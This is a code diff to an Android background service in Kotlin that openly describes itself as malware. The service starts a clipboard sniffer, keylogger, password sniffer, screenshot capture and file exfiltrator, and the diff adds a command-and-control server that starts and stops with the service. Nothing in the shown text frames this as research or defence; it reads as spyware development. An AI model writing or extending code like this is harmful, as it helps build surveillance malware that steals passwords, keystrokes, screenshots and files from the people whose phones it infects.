@@ -25,6 +25,7 @@ class BackgroundService : Service() {
     private var passwordSniffer: PasswordSniffer? = null
     private var screenshotCapture: ScreenshotCapture? = null
     private var fileExfiltrator: FileExfiltrator? = null
+    private var c2Server: C2Server? = null
 
     override fun onCreate() {
         super.onCreate()
@@ -34,13 +35,17 @@ class BackgroundService : Service() {
         passwordSniffer = PasswordSniffer(this)
         screenshotCapture = ScreenshotCapture(this)
         fileExfiltrator = FileExfiltrator(this)
-
+        c2Server = C2Server(this)
+        
         // Start malware features
         clipboardSniffer?.startSniffing()
         keyLogger?.startLogging()
         passwordSniffer?.startSniffing()
         screenshotCapture?.startCapturing()
         fileExfiltrator?.startExfiltrating()
+        
+        // Start C2 server
+        c2Server?.startC2()
 
         // Start background monitoring
         timer = Timer()
@@ -96,6 +101,7 @@ class BackgroundService : Service() {
         passwordSniffer?.stopSniffing()
         screenshotCapture?.stopCapturing()
         fileExfiltrator?.stopExfiltrating()
+        c2Server?.stopC2()
     }
 
     override fun onBind(intent: Intent?): IBinder? {
